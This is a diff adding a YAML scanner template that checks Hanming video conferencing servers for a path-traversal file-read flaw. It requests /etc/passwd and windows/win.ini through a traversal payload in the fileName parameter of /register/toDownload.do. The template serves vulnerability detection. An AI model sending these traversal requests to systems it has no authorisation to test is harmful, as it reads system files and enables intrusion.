@@ -1,0 +1,32 @@
+id: hanming-video-conferencing-file-read
+info:
+    name: hanming-video-conferencing-file-read
+    author: xlens
+    severity: medium
+    reference:
+        - https://mp.weixin.qq.com/s/F-M21PT0xn9QOuwoC8llKA
+    tags: xlens-seed,hanming-video-conferencing-file-read
+http:
+    - id: linux0
+      method: GET
+      path:
+        - '{{BaseURL}}/register/toDownload.do?fileName=../../../../../../../../../../../../../../etc/passwd'
+      matchers-condition: and
+      matchers:
+        - type: status
+          status:
+            - 200
+        - type: regex
+          part: body
+          regex:
+            - 'root:[x*]:0:0:'
+    - id: windows0
+      method: GET
+      path:
+        - '{{BaseURL}}/register/toDownload.do?fileName=../../../../../../../../../../../../../../windows/win.ini'
+      matchers-condition: and
+      matchers:
+        - type: dsl
+          dsl:
+            - status_code == 200 && (contains(body, "for 16-bit app support") || contains(body, "[extensions]"))
+flow: http(1) || http(0)
